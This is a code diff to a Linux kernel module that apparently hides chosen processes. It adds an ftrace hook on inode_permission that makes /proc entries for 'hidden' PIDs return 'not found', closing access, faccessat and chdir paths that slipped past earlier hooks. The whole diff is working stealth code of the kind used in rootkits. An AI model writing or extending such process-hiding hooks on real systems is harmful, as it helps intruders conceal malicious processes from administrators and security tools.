@@ -1,5 +1,6 @@
 #include "../include/core.h"
 #include <linux/fs_struct.h>
+#include <linux/rculist.h>
 #include "../ftrace/hook_helper.h"
 #include "../include/hidden_pids.h"
 #include "../include/hiding_stat.h"
@@ -2104,6 +2105,44 @@ NCH_K_DENY1(compat_utimes, di)
 NCH_K_DENY1(compat_futimesat, di)
 NCH_K_DENY1(compat_utimensat, di)
 
+/* inode_permission backstop: access(2), faccessat(2) and chdir(2) reach
+ * the resolved inode without a path hook that can see through a symlink
+ * on <4.17. Walk the procfs inode's alias dentries under RCU and deny a
+ * hidden PID (self-tgid exemption lives in nch_dentry_hidden_proc_pid). */
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(3,19,0)
+#define NCH_D_ALIAS_FIELD d_u.d_alias
+#else
+#define NCH_D_ALIAS_FIELD d_alias
+#endif
+static notrace bool nch_inode_hidden_proc_pid(struct inode *inode)
+{
+    struct dentry *d;
+    bool hidden = false;
+
+    if (!inode || !inode->i_sb || !inode->i_sb->s_type ||
+        !inode->i_sb->s_type->name ||
+        strcmp(inode->i_sb->s_type->name, "proc") != 0)
+        return false;
+    rcu_read_lock();
+    hlist_for_each_entry_rcu(d, &inode->i_dentry, NCH_D_ALIAS_FIELD) {
+        if (nch_dentry_hidden_proc_pid(d)) {
+            hidden = true;
+            break;
+        }
+    }
+    rcu_read_unlock();
+    return hidden;
+}
+static int (*kp_inode_permission)(struct pt_regs *);
+static notrace int kpf_inode_permission(struct pt_regs *regs)
+{
+    struct inode *inode = (struct inode *)regs->di;
+
+    if (nch_inode_hidden_proc_pid(inode))
+        return -ENOENT;
+    return 0;
+}
+
 /* Resolved-path backstop for open aliases (symlinks, dirfd/cwd) that
  * bypass the raw-string hooks. vfs_open (4.4) takes const struct path *
  * in arg1; finish_open (3.10/4.4) takes the dentry in arg2. */
@@ -2132,6 +2171,7 @@ static struct ftrace_hook hooks[] = {
     HOOK("sys_creat",   hook_creat_arg1, NULL),
     HOOK("vfs_open",    kpf_vfs_open, &kp_vfs_open),
     HOOK("finish_open", kpf_finish_open, &kp_finish_open),
+    HOOK("inode_permission", kpf_inode_permission, &kp_inode_permission),
     /* second tier — see the comment above */
     HOOK("sys_link",            kpf_link,            &kp_link),
     HOOK("sys_statfs",          kpf_statfs,          &kp_statfs),
